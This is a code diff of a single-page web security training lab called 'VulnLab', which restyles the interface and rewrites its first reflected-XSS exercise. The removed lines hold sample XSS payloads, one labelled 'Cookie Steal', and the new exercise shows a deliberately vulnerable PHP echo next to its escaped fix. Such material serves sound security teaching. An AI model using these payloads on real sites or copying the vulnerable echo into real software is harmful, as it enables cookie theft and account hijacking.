@@ -4,743 +4,915 @@
 <meta charset="UTF-8"/>
 <meta name="viewport" content="width=device-width,initial-scale=1.0"/>
 <title>VulnLab — Web Security Testing Ground</title>
-<link rel="preconnect" href="https://fonts.googleapis.com"/>
 <link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Orbitron:wght@400;700;900&family=Rajdhani:wght@400;600;700&display=swap" rel="stylesheet"/>
 <style>
-:root {
-  --bg:       #050708;
-  --surface:  #0a0d11;
-  --panel:    #0e1318;
-  --border:   #1a2030;
-  --border2:  #243050;
-  --text:     #a8b8c8;
-  --bright:   #d8e8f8;
-  --muted:    #3a4a5a;
-  --green:    #00ff88;
-  --cyan:     #00d4ff;
-  --red:      #ff3355;
-  --orange:   #ff8833;
-  --yellow:   #ffcc00;
-  --purple:   #cc77ff;
-  --mono:     'Share Tech Mono', monospace;
-  --display:  'Orbitron', sans-serif;
-  --ui:       'Rajdhani', sans-serif;
+:root{
+  --bg:#050708;--surface:#0a0d11;--panel:#0e1318;
+  --border:#1a2030;--border2:#243050;--text:#a8b8c8;--bright:#d8e8f8;--muted:#3a4a5a;
+  --green:#00ff88;--cyan:#00d4ff;--red:#ff3355;--orange:#ff8833;--yellow:#ffcc00;--purple:#cc77ff;
+  --mono:'Share Tech Mono',monospace;--display:'Orbitron',sans-serif;--ui:'Rajdhani',sans-serif;
 }
 *{box-sizing:border-box;margin:0;padding:0}
 html,body{height:100%;overflow:hidden}
-body{background:var(--bg);color:var(--text);font-family:var(--mono);font-size:12px;display:flex;flex-direction:column}
+body{background:var(--bg);color:var(--text);font-family:var(--mono);font-size:13px;display:flex;flex-direction:column}
+body::before{content:'';position:fixed;inset:0;background:repeating-linear-gradient(0deg,transparent,transparent 2px,rgba(0,255,136,0.012) 2px,rgba(0,255,136,0.012) 4px);pointer-events:none;z-index:9999}
 
-/* Scanline overlay */
-body::before{content:'';position:fixed;inset:0;background:repeating-linear-gradient(0deg,transparent,transparent 2px,rgba(0,255,136,0.015) 2px,rgba(0,255,136,0.015) 4px);pointer-events:none;z-index:9999}
-
-/* Header */
-header{
-  background:var(--surface);
-  border-bottom:1px solid var(--border);
-  padding:0 20px;
-  height:56px;
-  display:flex;align-items:center;justify-content:space-between;
-  flex-shrink:0;
-}
-.logo{font-family:var(--display);font-size:16px;font-weight:900;letter-spacing:3px;color:var(--green);text-shadow:0 0 20px rgba(0,255,136,0.5)}
+/* HEADER */
+header{background:var(--surface);border-bottom:1px solid var(--border);padding:0 20px;height:52px;display:flex;align-items:center;justify-content:space-between;flex-shrink:0}
+.logo{font-family:var(--display);font-size:15px;font-weight:900;letter-spacing:3px;color:var(--green);text-shadow:0 0 20px rgba(0,255,136,0.4)}
 .logo span{color:var(--cyan)}
-.header-meta{display:flex;align-items:center;gap:20px;font-family:var(--ui);font-size:12px}
-.header-badge{padding:3px 10px;border:1px solid;border-radius:2px;letter-spacing:1px;font-weight:700;font-size:10px}
-.badge-warn{border-color:var(--red);color:var(--red)}
-.badge-info{border-color:var(--cyan);color:var(--cyan)}
-.blink{animation:blink 1.2s step-end infinite}
-@keyframes blink{0%,100%{opacity:1}50%{opacity:0}}
+.hbadge{padding:3px 10px;border:1px solid;border-radius:2px;letter-spacing:1px;font-weight:700;font-size:10px;font-family:var(--ui)}
+.hw{border-color:var(--red);color:var(--red)}
+.hi{border-color:var(--cyan);color:var(--cyan)}
+.blink{animation:bl 1.2s step-end infinite}
+@keyframes bl{0%,100%{opacity:1}50%{opacity:0}}
 
-/* Layout */
-.app{display:grid;grid-template-columns:270px 1fr;flex:1;overflow:hidden}
+/* LAYOUT */
+.app{display:grid;grid-template-columns:260px 1fr;flex:1;overflow:hidden;height:calc(100vh - 52px)}
 
-/* Sidebar */
-.sidebar{background:var(--surface);border-right:1px solid var(--border);overflow-y:auto;display:flex;flex-direction:column}
-.sidebar-header{padding:12px 16px;border-bottom:1px solid var(--border);font-family:var(--ui);font-size:11px;letter-spacing:2px;color:var(--muted);font-weight:700}
-.cat-label{padding:10px 16px 4px;font-size:9px;letter-spacing:2px;color:var(--muted);font-weight:700;text-transform:uppercase;border-top:1px solid var(--border);margin-top:4px}
-.cat-label:first-of-type{border-top:none}
-
-.vuln-item{
-  display:flex;align-items:center;gap:8px;
-  padding:8px 16px;cursor:pointer;
-  border-left:2px solid transparent;
-  transition:all 0.15s;
-  font-family:var(--ui);font-size:13px;font-weight:600;
-  color:var(--text);
-}
-.vuln-item:hover{background:#ffffff06;color:var(--bright)}
-.vuln-item.active{background:#00ff8812;border-left-color:var(--green);color:var(--green)}
-.diff{font-size:9px;padding:2px 6px;border-radius:2px;letter-spacing:1px;font-weight:700;margin-left:auto;flex-shrink:0}
+/* SIDEBAR */
+.sb{background:var(--surface);border-right:1px solid var(--border);overflow-y:auto;display:flex;flex-direction:column}
+.sb-hd{padding:10px 14px;border-bottom:1px solid var(--border);font-family:var(--ui);font-size:10px;letter-spacing:2px;color:var(--muted);font-weight:700}
+.cat{padding:8px 14px 3px;font-size:9px;letter-spacing:2px;color:var(--muted);font-weight:700;text-transform:uppercase;border-top:1px solid var(--border);margin-top:2px}
+.cat:first-of-type{border-top:none;margin-top:0}
+.vi{display:flex;align-items:center;gap:7px;padding:8px 14px;cursor:pointer;border-left:2px solid transparent;transition:all .15s;font-family:var(--ui);font-size:13px;font-weight:600;color:var(--text);user-select:none}
+.vi:hover{background:#ffffff07;color:var(--bright)}
+.vi.active{background:#00ff8810;border-left-color:var(--green);color:var(--green)}
+.vn{font-size:9px;padding:2px 5px;border-radius:2px;letter-spacing:1px;font-weight:700;margin-left:auto;flex-shrink:0}
 .easy{background:#003322;color:var(--green)}
-.medium{background:#332200;color:var(--orange)}
+.med{background:#332200;color:var(--orange)}
 .hard{background:#220011;color:var(--red)}
-.expert{background:#220033;color:var(--purple)}
+.exp{background:#220033;color:var(--purple)}
+.num{background:var(--border2);color:var(--muted);font-size:9px;padding:1px 5px;border-radius:2px;font-family:var(--mono);flex-shrink:0}
+.prog-wrap{padding:14px;border-top:1px solid var(--border);margin-top:auto}
+.prog-label{font-family:var(--ui);font-size:10px;color:var(--muted);margin-bottom:4px;letter-spacing:1px}
+.prog-num{font-family:var(--display);font-size:20px;color:var(--green)}
+.prog-bar{height:3px;background:var(--border);border-radius:2px;margin-top:4px}
+.prog-fill{height:100%;background:linear-gradient(90deg,var(--green),var(--cyan));border-radius:2px;transition:width .5s;width:0%}
 
-/* Main */
-.main{display:flex;flex-direction:column;overflow:hidden}
+/* MAIN */
+.main{overflow-y:auto;padding:22px;display:flex;flex-direction:column;gap:18px}
 
-/* Lab area */
-.lab-area{flex:1;overflow-y:auto;padding:24px;display:flex;flex-direction:column;gap:20px}
-
-/* Cards */
-.vuln-header{display:flex;align-items:flex-start;justify-content:space-between;gap:16px}
-.vuln-title{font-family:var(--display);font-size:18px;font-weight:700;color:var(--bright);letter-spacing:1px}
-.vuln-meta{display:flex;align-items:center;gap:10px;flex-wrap:wrap;margin-top:6px}
-.cve-badge{padding:3px 10px;border:1px solid var(--border2);border-radius:2px;font-size:10px;color:var(--cyan);letter-spacing:1px}
-.owasp-badge{padding:3px 10px;border:1px solid #332200;border-radius:2px;font-size:10px;color:var(--orange);letter-spacing:1px}
-
+/* CARDS */
+.vtitle{font-family:var(--display);font-size:17px;font-weight:700;color:var(--bright);letter-spacing:1px}
+.vmeta{display:flex;align-items:center;gap:8px;flex-wrap:wrap;margin-top:8px}
+.cvebadge{padding:3px 9px;border:1px solid var(--border2);border-radius:2px;font-size:10px;color:var(--cyan);letter-spacing:1px;font-family:var(--mono)}
+.owaspbadge{padding:3px 9px;border:1px solid #332200;border-radius:2px;font-size:10px;color:var(--orange);letter-spacing:1px}
+.dfbadge{font-size:10px;font-weight:700;letter-spacing:1px;font-family:var(--ui)}
 .card{background:var(--panel);border:1px solid var(--border);border-radius:4px;overflow:hidden}
-.card-header{padding:10px 16px;border-bottom:1px solid var(--border);font-family:var(--ui);font-size:11px;letter-spacing:2px;color:var(--muted);font-weight:700;display:flex;align-items:center;gap:8px}
-.card-header .dot{width:6px;height:6px;border-radius:50%}
-.card-body{padding:16px}
+.chd{padding:9px 14px;border-bottom:1px solid var(--border);font-family:var(--ui);font-size:10px;letter-spacing:2px;color:var(--muted);font-weight:700;display:flex;align-items:center;gap:8px;cursor:pointer}
+.chd .dot{width:6px;height:6px;border-radius:50%;flex-shrink:0}
+.cbd{padding:16px}
+.desc{line-height:1.9;color:var(--text);font-family:var(--ui);font-size:13px}
+.desc code{background:#1a2030;padding:2px 6px;border-radius:2px;font-family:var(--mono);font-size:11px;color:var(--cyan)}
 
-.desc-text{line-height:1.8;color:var(--text);font-family:var(--ui);font-size:13px}
-.desc-text code{background:#1a2030;padding:2px 6px;border-radius:2px;font-family:var(--mono);font-size:11px;color:var(--cyan)}
-
-/* Interactive lab */
-.lab-grid{display:grid;grid-template-columns:1fr 1fr;gap:16px}
-@media(max-width:900px){.lab-grid{grid-template-columns:1fr}}
-
-.field-group{display:flex;flex-direction:column;gap:5px;margin-bottom:12px}
-.field-label{font-size:10px;letter-spacing:1.5px;text-transform:uppercase;color:var(--muted);font-weight:600;font-family:var(--ui)}
-input[type=text],input[type=password],input[type=number],textarea,select{
-  background:#07090c;border:1px solid var(--border2);color:var(--bright);
-  font-family:var(--mono);font-size:12px;border-radius:3px;padding:9px 12px;width:100%;outline:none;
-  transition:border-color 0.15s;
-}
+/* FORM ELEMENTS */
+.fg{display:flex;flex-direction:column;gap:5px;margin-bottom:12px}
+.fl{font-size:10px;letter-spacing:1.5px;text-transform:uppercase;color:var(--muted);font-weight:600;font-family:var(--ui)}
+input,textarea,select{background:#07090c;border:1px solid var(--border2);color:var(--bright);font-family:var(--mono);font-size:12px;border-radius:3px;padding:8px 11px;width:100%;outline:none;transition:border-color .15s}
 input:focus,textarea:focus,select:focus{border-color:var(--cyan)}
 textarea{resize:vertical;min-height:70px;line-height:1.6}
 select option{background:var(--panel)}
 
-.btn{
-  padding:9px 18px;border:none;border-radius:3px;cursor:pointer;
-  font-family:var(--mono);font-size:12px;font-weight:700;letter-spacing:1px;
-  transition:all 0.15s;text-transform:uppercase;
-}
-.btn-exploit{background:var(--red);color:#fff}
-.btn-exploit:hover{background:#ff5577;box-shadow:0 0 15px rgba(255,51,85,0.4)}
-.btn-exploit:active{transform:scale(0.97)}
+/* BUTTONS */
+.btn{padding:8px 16px;border:none;border-radius:3px;cursor:pointer;font-family:var(--mono);font-size:12px;font-weight:700;letter-spacing:1px;transition:all .15s;text-transform:uppercase;display:inline-flex;align-items:center;gap:6px}
+.btn:active{transform:scale(0.97)}
+.btn-red{background:var(--red);color:#fff}
+.btn-red:hover{background:#ff5577;box-shadow:0 0 15px rgba(255,51,85,0.35)}
 .btn-cyan{background:var(--cyan);color:#000}
-.btn-cyan:hover{box-shadow:0 0 15px rgba(0,212,255,0.4)}
+.btn-cyan:hover{box-shadow:0 0 12px rgba(0,212,255,0.35)}
 .btn-green{background:var(--green);color:#000}
-.btn-green:hover{box-shadow:0 0 15px rgba(0,255,136,0.4)}
-.btn-row{display:flex;gap:8px;flex-wrap:wrap;margin-top:4px}
+.btn-green:hover{box-shadow:0 0 12px rgba(0,255,136,0.35)}
+.btn-ghost{background:transparent;color:var(--muted);border:1px solid var(--border2)}
+.btn-ghost:hover{color:var(--text);border-color:var(--text)}
+.btn-row{display:flex;gap:8px;flex-wrap:wrap;margin-top:8px}
 
-/* Output terminal */
-.terminal{
-  background:#020304;border:1px solid var(--border);border-radius:3px;
-  padding:14px;font-family:var(--mono);font-size:11px;line-height:1.8;
-  min-height:120px;max-height:300px;overflow-y:auto;
-  white-space:pre-wrap;word-break:break-all;
-}
-.terminal .prompt{color:var(--green)}
-.terminal .success{color:var(--green)}
-.terminal .error-t{color:var(--red)}
-.terminal .warn-t{color:var(--orange)}
-.terminal .info-t{color:var(--cyan)}
-.terminal .data{color:var(--bright)}
-.terminal .muted-t{color:var(--muted)}
+/* GRID */
+.grid2{display:grid;grid-template-columns:1fr 1fr;gap:16px}
 
-/* Hint / solution */
-.hint-box{background:#0a1020;border:1px solid var(--border2);border-left:3px solid var(--yellow);border-radius:3px;padding:12px 14px;font-family:var(--ui);font-size:13px;color:var(--text);line-height:1.7}
-.hint-box strong{color:var(--yellow)}
-.solution-box{background:#051008;border:1px solid var(--border);border-left:3px solid var(--green);border-radius:3px;padding:12px 14px;font-family:var(--mono);font-size:11px;line-height:1.9;color:var(--text);display:none}
-.solution-box.visible{display:block}
+/* TERMINAL */
+.term{background:#020304;border:1px solid var(--border);border-radius:3px;padding:13px;font-family:var(--mono);font-size:11px;line-height:1.8;min-height:130px;max-height:280px;overflow-y:auto;white-space:pre-wrap;word-break:break-all}
+.t-green{color:var(--green)}
+.t-red{color:var(--red)}
+.t-orange{color:var(--orange)}
+.t-cyan{color:var(--cyan)}
+.t-muted{color:var(--muted)}
+.t-bright{color:var(--bright)}
+.t-yellow{color:var(--yellow)}
 
-/* Payload chips */
-.payload-chips{display:flex;flex-wrap:wrap;gap:5px;margin-top:6px}
-.pchip{padding:3px 10px;background:#0a1520;border:1px solid var(--border2);border-radius:2px;font-size:10px;color:var(--cyan);cursor:pointer;font-family:var(--mono);transition:all 0.15s}
-.pchip:hover{background:#1a2530;border-color:var(--cyan)}
+/* PAYLOADS */
+.chips{display:flex;flex-wrap:wrap;gap:5px;margin-top:4px}
+.chip{padding:3px 9px;background:#0a1520;border:1px solid var(--border2);border-radius:2px;font-size:10px;color:var(--cyan);cursor:pointer;font-family:var(--mono);transition:all .15s;border:none;background:#0a1520;color:var(--cyan);border:1px solid var(--border2)}
+.chip:hover{background:#1a2530;color:var(--bright)}
 
-/* Welcome screen */
-.welcome{display:flex;flex-direction:column;align-items:center;justify-content:center;height:100%;text-align:center;gap:20px;padding:40px}
-.welcome-logo{font-family:var(--display);font-size:40px;font-weight:900;color:var(--green);text-shadow:0 0 40px rgba(0,255,136,0.4);letter-spacing:6px}
-.welcome-sub{font-family:var(--ui);font-size:16px;color:var(--text);letter-spacing:2px}
-.welcome-ascii{font-family:var(--mono);font-size:10px;color:var(--muted);line-height:1.4;margin:10px 0}
-.stat-row{display:flex;gap:30px;margin-top:10px}
-.stat{text-align:center}
-.stat-num{font-family:var(--display);font-size:24px;color:var(--cyan)}
-.stat-label{font-family:var(--ui);font-size:11px;color:var(--muted);letter-spacing:1px}
-.warning-box{background:#200010;border:1px solid var(--red);border-radius:4px;padding:14px 20px;font-family:var(--ui);font-size:12px;color:var(--text);line-height:1.7;max-width:600px}
-.warning-box strong{color:var(--red)}
+/* HINT / SOLUTION */
+.hint{background:#0a1020;border-left:3px solid var(--yellow);border:1px solid var(--border2);border-left:3px solid var(--yellow);border-radius:3px;padding:11px 13px;font-family:var(--ui);font-size:13px;color:var(--text);line-height:1.7;margin-top:12px}
+.hint strong{color:var(--yellow)}
+.sol{background:#040a06;border:1px solid var(--border);border-left:3px solid var(--green);border-radius:3px;padding:12px 14px;font-family:var(--mono);font-size:11px;line-height:1.9;color:var(--text);display:none;margin-top:8px;white-space:pre-wrap}
+.sol.show{display:block}
+.sol-toggle{margin-left:auto;font-size:9px;color:var(--muted)}
 
-/* Progress */
-.progress-bar-outer{height:3px;background:var(--border);border-radius:2px;margin-top:2px}
-.progress-bar-inner{height:100%;background:linear-gradient(90deg,var(--green),var(--cyan));border-radius:2px;transition:width 0.5s}
+/* WELCOME */
+.welcome{display:flex;flex-direction:column;align-items:center;justify-content:center;min-height:80vh;text-align:center;gap:18px;padding:40px}
+.w-ascii{font-family:var(--mono);font-size:9px;color:#1a3020;line-height:1.3}
+.w-title{font-family:var(--display);font-size:13px;color:var(--green);letter-spacing:4px}
+.stats{display:flex;gap:32px}
+.stat-n{font-family:var(--display);font-size:26px;color:var(--cyan)}
+.stat-l{font-family:var(--ui);font-size:10px;color:var(--muted);letter-spacing:1px}
+.warnbox{background:#180008;border:1px solid var(--red);border-radius:4px;padding:13px 18px;font-family:var(--ui);font-size:12px;color:var(--text);line-height:1.7;max-width:560px}
+.warnbox strong{color:var(--red)}
+
+/* DONE MARK */
+.done-btn{padding:7px 14px;font-size:11px}
+
+/* RENDER SANDBOX */
+.render-box{background:#07090c;border:1px solid var(--border);border-radius:3px;padding:12px;min-height:90px}
 
 /* Scrollbar */
-::-webkit-scrollbar{width:5px;height:5px}
+::-webkit-scrollbar{width:5px}
 ::-webkit-scrollbar-track{background:transparent}
 ::-webkit-scrollbar-thumb{background:var(--border2);border-radius:3px}
 ::-webkit-scrollbar-thumb:hover{background:var(--muted)}
-
-/* Badge numbers */
-.num{background:var(--border2);color:var(--muted);font-size:9px;padding:1px 5px;border-radius:2px;font-family:var(--mono);margin-right:2px}
-
-.tag{display:inline-block;padding:2px 7px;border-radius:2px;font-size:10px;letter-spacing:1px;font-family:var(--ui);font-weight:700}
-.tag-rce{background:#330010;color:var(--red)}
-.tag-auth{background:#001a33;color:var(--cyan)}
-.tag-injection{background:#1a1000;color:var(--orange)}
-.tag-crypto{background:#1a0033;color:var(--purple)}
 </style>
 </head>
 <body>
 
 <header>
   <div class="logo">VULN<span>LAB</span></div>
-  <div class="header-meta">
-    <span class="header-badge badge-warn">⚠ EDUCATIONAL USE ONLY</span>
-    <span class="header-badge badge-info">18 VULNERABILITIES</span>
+  <div style="display:flex;align-items:center;gap:14px">
+    <span class="hbadge hw">⚠ EDUCATIONAL USE ONLY</span>
+    <span class="hbadge hi">18 LABS · 50+ CVEs</span>
     <span style="color:var(--green);font-family:var(--mono);font-size:11px"><span class="blink">█</span> READY</span>
   </div>
 </header>
 
 <div class="app">
 
-<!-- SIDEBAR -->
-<aside class="sidebar">
-  <div class="sidebar-header">// SELECT VULNERABILITY</div>
+<!-- ═══ SIDEBAR ═══ -->
+<aside class="sb">
+  <div class="sb-hd">// SELECT VULNERABILITY</div>
 
-  <div class="cat-label">🟢 EASY — Tier 1</div>
-  <div class="vuln-item" onclick="showVuln('xss-reflected')"><span class="num">01</span>XSS Reflected<span class="diff easy">EASY</span></div>
-  <div class="vuln-item" onclick="showVuln('open-redirect')"><span class="num">02</span>Open Redirect<span class="diff easy">EASY</span></div>
-  <div class="vuln-item" onclick="showVuln('idor')"><span class="num">03</span>IDOR<span class="diff easy">EASY</span></div>
-  <div class="vuln-item" onclick="showVuln('info-disclosure')"><span class="num">04</span>Info Disclosure<span class="diff easy">EASY</span></div>
-  <div class="vuln-item" onclick="showVuln('default-creds')"><span class="num">05</span>Default Credentials<span class="diff easy">EASY</span></div>
+  <div class="cat">🟢 EASY — Tier 1</div>
+  <div class="vi" data-key="xss-r"><span class="num">01</span>Reflected XSS<span class="vn easy">EASY</span></div>
+  <div class="vi" data-key="open-redirect"><span class="num">02</span>Open Redirect<span class="vn easy">EASY</span></div>
+  <div class="vi" data-key="idor"><span class="num">03</span>IDOR<span class="vn easy">EASY</span></div>
+  <div class="vi" data-key="info-disc"><span class="num">04</span>Info Disclosure<span class="vn easy">EASY</span></div>
+  <div class="vi" data-key="def-creds"><span class="num">05</span>Default Credentials<span class="vn easy">EASY</span></div>
 
-  <div class="cat-label">🟡 MEDIUM — Tier 2</div>
-  <div class="vuln-item" onclick="showVuln('xss-stored')"><span class="num">06</span>XSS Stored<span class="diff medium">MED</span></div>
-  <div class="vuln-item" onclick="showVuln('xss-dom')"><span class="num">07</span>XSS DOM-Based<span class="diff medium">MED</span></div>
-  <div class="vuln-item" onclick="showVuln('sqli')"><span class="num">08</span>SQL Injection<span class="diff medium">MED</span></div>
-  <div class="vuln-item" onclick="showVuln('csrf')"><span class="num">09</span>CSRF<span class="diff medium">MED</span></div>
-  <div class="vuln-item" onclick="showVuln('clickjacking')"><span class="num">10</span>Clickjacking<span class="diff medium">MED</span></div>
-  <div class="vuln-item" onclick="showVuln('path-traversal')"><span class="num">11</span>Path Traversal<span class="diff medium">MED</span></div>
+  <div class="cat">🟡 MEDIUM — Tier 2</div>
+  <div class="vi" data-key="xss-stored"><span class="num">06</span>Stored XSS<span class="vn med">MED</span></div>
+  <div class="vi" data-key="xss-dom"><span class="num">07</span>DOM XSS<span class="vn med">MED</span></div>
+  <div class="vi" data-key="sqli"><span class="num">08</span>SQL Injection<span class="vn med">MED</span></div>
+  <div class="vi" data-key="csrf"><span class="num">09</span>CSRF<span class="vn med">MED</span></div>
+  <div class="vi" data-key="clickjack"><span class="num">10</span>Clickjacking<span class="vn med">MED</span></div>
+  <div class="vi" data-key="path-trav"><span class="num">11</span>Path Traversal<span class="vn med">MED</span></div>
 
-  <div class="cat-label">🔴 HARD — Tier 3</div>
-  <div class="vuln-item" onclick="showVuln('cmd-injection')"><span class="num">12</span>Command Injection<span class="diff hard">HARD</span></div>
-  <div class="vuln-item" onclick="showVuln('jwt')"><span class="num">13</span>JWT Attacks<span class="diff hard">HARD</span></div>
-  <div class="vuln-item" onclick="showVuln('xxe')"><span class="num">14</span>XXE Injection<span class="diff hard">HARD</span></div>
-  <div class="vuln-item" onclick="showVuln('ssrf')"><span class="num">15</span>SSRF<span class="diff hard">HARD</span></div>
+  <div class="cat">🔴 HARD — Tier 3</div>
+  <div class="vi" data-key="cmd-inject"><span class="num">12</span>Command Injection<span class="vn hard">HARD</span></div>
+  <div class="vi" data-key="jwt"><span class="num">13</span>JWT Attacks<span class="vn hard">HARD</span></div>
+  <div class="vi" data-key="xxe"><span class="num">14</span>XXE Injection<span class="vn hard">HARD</span></div>
+  <div class="vi" data-key="ssrf"><span class="num">15</span>SSRF<span class="vn hard">HARD</span></div>
 
-  <div class="cat-label">💜 EXPERT — Tier 4</div>
-  <div class="vuln-item" onclick="showVuln('ssti')"><span class="num">16</span>SSTI<span class="diff expert">EXPERT</span></div>
-  <div class="vuln-item" onclick="showVuln('proto-pollution')"><span class="num">17</span>Prototype Pollution<span class="diff expert">EXPERT</span></div>
-  <div class="vuln-item" onclick="showVuln('deserialization')"><span class="num">18</span>Insecure Deserializ.<span class="diff expert">EXPERT</span></div>
+  <div class="cat">💜 EXPERT — Tier 4</div>
+  <div class="vi" data-key="ssti"><span class="num">16</span>SSTI<span class="vn exp">EXPERT</span></div>
+  <div class="vi" data-key="proto-poll"><span class="num">17</span>Prototype Pollution<span class="vn exp">EXPERT</span></div>
+  <div class="vi" data-key="deser"><span class="num">18</span>Insecure Deserializ.<span class="vn exp">EXPERT</span></div>
 
-  <div style="padding:16px;margin-top:auto;border-top:1px solid var(--border)">
-    <div style="font-family:var(--ui);font-size:11px;color:var(--muted);margin-bottom:8px">PROGRESS</div>
-    <div style="font-family:var(--display);font-size:22px;color:var(--green)" id="progress-num">0/18</div>
-    <div class="progress-bar-outer"><div class="progress-bar-inner" id="progress-bar" style="width:0%"></div></div>
-    <div style="font-family:var(--ui);font-size:10px;color:var(--muted);margin-top:5px">labs completed</div>
+  <div class="prog-wrap">
+    <div class="prog-label">PROGRESS</div>
+    <div class="prog-num" id="prog-num">0 / 18</div>
+    <div class="prog-bar"><div class="prog-fill" id="prog-fill"></div></div>
+    <div style="font-family:var(--ui);font-size:10px;color:var(--muted);margin-top:4px">labs completed</div>
   </div>
 </aside>
 
-<!-- MAIN PANEL -->
-<div class="main">
-<div class="lab-area" id="lab-area">
-  <!-- Welcome -->
-  <div class="welcome" id="welcome-screen">
-    <div class="welcome-ascii">
+<!-- ═══ MAIN ═══ -->
+<div class="main" id="main">
+  <div class="welcome">
+    <div class="w-ascii">
 ██╗   ██╗██╗   ██╗██╗     ███╗   ██╗██╗      █████╗ ██████╗
 ██║   ██║██║   ██║██║     ████╗  ██║██║     ██╔══██╗██╔══██╗
 ██║   ██║██║   ██║██║     ██╔██╗ ██║██║     ███████║██████╔╝
 ╚██╗ ██╔╝██║   ██║██║     ██║╚██╗██║██║     ██╔══██║██╔══██╗
  ╚████╔╝ ╚██████╔╝███████╗██║ ╚████║███████╗██║  ██║██████╔╝
-  ╚═══╝   ╚═════╝ ╚══════╝╚═╝  ╚═══╝╚══════╝╚═╝  ╚═╝╚═════╝ </div>
-    <div class="welcome-sub">WEB SECURITY VULNERABILITY TESTING LAB</div>
-    <div class="stat-row">
-      <div class="stat"><div class="stat-num">18</div><div class="stat-label">VULNERABILITIES</div></div>
-      <div class="stat"><div class="stat-num">4</div><div class="stat-label">DIFFICULTY TIERS</div></div>
-      <div class="stat"><div class="stat-num">50+</div><div class="stat-label">CVE REFERENCES</div></div>
+  ╚═══╝   ╚═════╝ ╚══════╝╚═╝  ╚═══╝╚══════╝╚═╝  ╚═╝╚═════╝</div>
+    <div class="w-title">WEB SECURITY VULNERABILITY TESTING LAB</div>
+    <div class="stats">
+      <div><div class="stat-n">18</div><div class="stat-l">VULNERABILITIES</div></div>
+      <div><div class="stat-n">4</div><div class="stat-l">TIERS</div></div>
+      <div><div class="stat-n">50+</div><div class="stat-l">CVE REFS</div></div>
     </div>
-    <div class="warning-box">
+    <div class="warnbox">
       <strong>⚠ EDUCATIONAL USE ONLY</strong><br>
-      This lab simulates vulnerabilities in a safe, sandboxed environment. All exploits run client-side only — no real servers are harmed. This tool is designed for security students, CTF players, and penetration testers to learn attack and defense techniques. Do <strong>NOT</strong> use these techniques on systems you do not own or have explicit permission to test.
+      All exploits run client-side in a sandboxed simulation. No real servers are affected.
+      Designed for security students, CTF players, and penetration testers.
+      Do <strong>NOT</strong> use these techniques on systems you don't own.
     </div>
-    <div style="font-family:var(--mono);font-size:11px;color:var(--muted)">← Select a vulnerability from the sidebar to begin</div>
+    <div style="font-family:var(--ui);font-size:12px;color:var(--muted)">← Select a vulnerability from the sidebar to begin</div>
   </div>
 </div>
-</div>
 
-</div><!-- end .app -->
+</div><!-- .app -->
 
 <script>
-// ─── State ───────────────────────────────────────────────────────────────
+'use strict';
+
+// ══════════════════════════════════════════════════════════
+//  UTILITIES
+// ══════════════════════════════════════════════════════════
+function H(s){ return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;'); }
+
+function termSet(id, html){ const e=document.getElementById(id); if(e) e.innerHTML=html; }
+function termAdd(id, html){ const e=document.getElementById(id); if(e) e.innerHTML+='\n'+html; }
+
+function delay(ms){ return new Promise(r=>setTimeout(r,ms)); }
+
+// ══════════════════════════════════════════════════════════
+//  STATE
+// ══════════════════════════════════════════════════════════
 const completed = new Set();
+let currentKey = null;
 
-// ─── VULNERABILITY DEFINITIONS ────────────────────────────────────────────
-const vulns = {
+// ══════════════════════════════════════════════════════════
+//  VULN DATA
+// ══════════════════════════════════════════════════════════
+const VULNS = {
 
-'xss-reflected': {
+/* ── 01 REFLECTED XSS ─────────────────────────────────── */
+'xss-r': {
   title: 'Reflected XSS',
-  cves: ['CVE-2023-44487','CVE-2022-24785','CVE-2021-44228 (log4j reflected)'],
-  owasp: 'A03:2021 — Injection',
-  tags: ['injection'],
-  diff: 'easy',
-  desc: `<strong>Reflected XSS</strong> occurs when user input is echoed back in the HTTP response without sanitization. The payload is injected in a request (URL, form, header) and reflected immediately. Unlike stored XSS, it requires the victim to click a crafted link. Used for session hijacking, phishing, and credential theft.`,
-  lab: () => `
-    <div class="lab-grid">
-      <div>
-        <div class="field-group">
-          <div class="field-label">Search Query (reflected in page)</div>
-          <input type="text" id="xss-r-input" placeholder='Try: <script>alert("XSS")<\/script>' value=""/>
+  diff: 'EASY', diffClass: 'easy',
+  cves: ['CVE-2023-44487','CVE-2022-24785'],
+  owasp: 'A03:2021 Injection',
+  desc: '<strong>Reflected XSS</strong> occurs when user input is echoed back in the HTTP response without sanitization. The payload travels in the request URL/form and is reflected immediately. Used for session hijacking, phishing, and credential theft via crafted links.',
+  sol: `// VULNERABLE (PHP):
+echo "<p>Results for: " . $_GET['q'] . "</p>";
+
+// FIXED — always escape output:
+echo "<p>Results for: " . htmlspecialchars($_GET['q'], ENT_QUOTES, 'UTF-8') . "</p>";
+
+// Also add CSP header:
+Content-Security-Policy: default-src 'self'; script-src 'nonce-{RANDOM}'`,
+  render: function(el){
+    el.innerHTML = `
+      <div class="grid2">
+        <div>
+          <div class="fg">
+            <label class="fl">Search Query (reflected in page)</label>
+            <input id="xr-inp" type="text" value="" placeholder='Try: &lt;img src=x onerror=alert(1)&gt;'/>
+          </div>
+          <div class="chips" id="xr-chips"></div>
+          <div class="btn-row">
+            <button class="btn btn-red" id="xr-exploit">▶ EXPLOIT (no sanitize)</button>
+            <button class="btn btn-green" id="xr-defend">✓ DEFENDED (sanitized)</button>
+          </div>
         </div>
-        <div class="payload-chips">
-          <div class="pchip" onclick="injectPayload('xss-r-input','&lt;script&gt;alert(1)&lt;/script&gt;')">Basic Alert</div>
-          <div class="pchip" onclick="injectPayload('xss-r-input','&lt;img src=x onerror=alert(document.cookie)&gt;')">Cookie Steal</div>
-          <div class="pchip" onclick="injectPayload('xss-r-input','&lt;svg onload=alert(document.domain)&gt;')">SVG Payload</div>
-          <div class="pchip" onclick="injectPayload('xss-r-input','javascript:alert(1)')">JS URI</div>
-          <div class="pchip" onclick="injectPayload('xss-r-input','&lt;details open ontoggle=alert(1)&gt;')">HTML5 Event</div>
-        </div>
-        <div class="btn-row" style="margin-top:12px">
-          <button class="btn btn-exploit" onclick="xssReflected()">▶ EXPLOIT</button>
-          <button class="btn btn-cyan" onclick="xssDefended()">DEFENDED (sanitized)</button>
+        <div>
+          <div class="fl" style="margin-bottom:6px">SIMULATED SERVER RESPONSE</div>
+          <div class="render-box" id="xr-out"><span style="color:var(--muted)">// Output appears here...</span></div>
         </div>
       </div>
-      <div>
-        <div class="field-label" style="margin-bottom:6px">SIMULATED SERVER RESPONSE</div>
